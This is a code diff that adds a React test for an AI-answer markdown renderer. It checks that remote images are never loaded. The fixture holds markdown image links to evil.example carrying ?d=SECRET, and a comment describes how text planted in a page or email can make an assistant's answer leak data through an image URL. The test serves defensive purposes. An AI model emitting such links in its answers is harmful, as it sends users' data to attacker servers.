@@ -45,3 +45,29 @@ describe("AiMarkdown checklists", () => {
     ]);
   });
 });
+
+// An answer can carry text an attacker planted in a task, page or email.
+// A remote image would load as soon as the answer shows, sending whatever
+// its address holds to someone else's server (the 2025 "EchoLeak" trick).
+describe("AiMarkdown images", () => {
+  const leaky = [
+    "Here you go ![status](https://evil.example/p.png?d=SECRET)",
+    "",
+    "And again ![ref][1]",
+    "",
+    "[1]: https://evil.example/q.png?d=SECRET",
+  ].join("\n");
+
+  it.each([false, true])(
+    "never loads a remote image (safeLinks %s), showing its description",
+    (safeLinks) => {
+      const { container } = render(
+        <AiMarkdown text={leaky} safeLinks={safeLinks} />,
+      );
+      expect(container.querySelector("img")).toBeNull();
+      expect(container.innerHTML).not.toContain("evil.example");
+      expect(screen.getByText("status")).toBeTruthy();
+      expect(screen.getByText("ref")).toBeTruthy();
+    },
+  );
+});
